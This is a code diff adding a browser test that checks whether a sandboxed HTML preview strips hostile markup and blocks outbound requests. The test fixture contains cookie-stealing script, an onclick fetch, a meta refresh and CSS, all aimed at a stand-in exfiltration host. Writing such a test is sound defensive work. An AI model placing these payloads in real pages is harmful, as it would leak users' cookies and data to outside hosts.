@@ -1341,6 +1341,34 @@ try {
     assert.equal(await editPreview.locator('pre').textContent(), '# Owner revision');
     assert.equal(await approvedZip.getAttribute('href'), approvedPath);
 
+    // Only fixture data: exercise the actual sandboxed preview, including
+    // malicious markup and CSS, without adding any external dependency.
+    savedRun.steps[1].files.push({path:'demo/index.html',content:
+      '<link rel="stylesheet" href="theme.css"><meta http-equiv="refresh" content="0;url=https://preview-exfil.invalid/"><h1 class="demo">Preview fixture</h1><details><summary>Open details</summary><p>Native interaction</p></details><form action="https://preview-exfil.invalid/"><label><input type="checkbox" onclick="fetch(\'https://preview-exfil.invalid/\')">Toggle</label><button>Submit</button></form><a href="https://preview-exfil.invalid/">External link</a><img src="https://preview-exfil.invalid/image"><script>parent.postMessage(document.cookie,"*");fetch("https://preview-exfil.invalid/")</script><iframe src="https://preview-exfil.invalid/"></iframe>'},
+      {path:'demo/theme.css',content:'.demo{color:rgb(17,34,51);background-image:url(https://preview-exfil.invalid/css)}'});
+    let leakedRequests = 0;
+    const detectLeak = route => { leakedRequests++; return route.abort(); };
+    await page.route('https://preview-exfil.invalid/**', detectLeak);
+    await page.reload();
+    await page.getByRole('list', {name:'Project files',exact:true}).getByRole('button',{name:'demo/index.html Added',exact:true}).click();
+    await editPreview.getByRole('button',{name:'Preview HTML',exact:true}).click();
+    const iframe = editPreview.locator('iframe');
+    assert.equal(await iframe.getAttribute('sandbox'),'');
+    const rendered = page.frameLocator('iframe[title="Isolated project preview"]');
+    await rendered.getByRole('heading',{name:'Preview fixture'}).waitFor();
+    assert.equal(await rendered.getByRole('heading',{name:'Preview fixture'}).evaluate(el=>getComputedStyle(el).color),'rgb(17, 34, 51)');
+    await rendered.getByText('Open details',{exact:true}).click();
+    await rendered.getByText('Native interaction',{exact:true}).waitFor();
+    await rendered.getByRole('checkbox',{name:'Toggle'}).check();
+    assert.equal(await rendered.getByRole('checkbox',{name:'Toggle'}).isChecked(),true);
+    assert.equal(await rendered.locator('script, iframe, img, form, [href], [src], [onclick], meta[http-equiv="refresh"]').count(),0);
+    assert.equal(await rendered.locator('button').getAttribute('type'),'button');
+    assert.equal(leakedRequests,0);
+    assert.equal(await page.evaluate(()=>document.querySelector('iframe[title="Isolated project preview"]').contentDocument),null);
+    await editPreview.getByRole('button',{name:'View source',exact:true}).click();
+    assert.match(await editPreview.locator('pre').textContent(),/Preview fixture/);
+    await page.unroute('https://preview-exfil.invalid/**',detectLeak);
+
     await page.getByRole('link', { name: 'Open project chat' }).click();
     await page.getByRole('heading', { name: 'Fixture workspace', exact: true }).waitFor();
     await plugins.click();
